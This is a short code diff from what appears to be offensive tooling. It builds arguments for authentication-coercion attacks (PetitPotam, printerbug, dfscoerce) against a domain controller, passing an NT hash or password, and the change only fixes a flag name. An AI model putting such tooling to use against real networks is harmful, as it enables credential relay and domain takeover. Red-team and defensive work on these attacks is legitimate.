@@ -107,7 +107,7 @@ def coercion_trigger_argv(method: str, victim_dc: str, listener_host: str,
     domain = cfg.domain
     secret: list[str] = []
     if cfg.nt_hash:
-        secret = ["-hashes", cfg.nt_hash]
+        secret = ["--hashes", cfg.nt_hash]
     elif cfg.password is not None:
         secret = ["-p", cfg.password]
     # Replace the standalone PetitPotam/printerbug/dfscoerce scripts with the
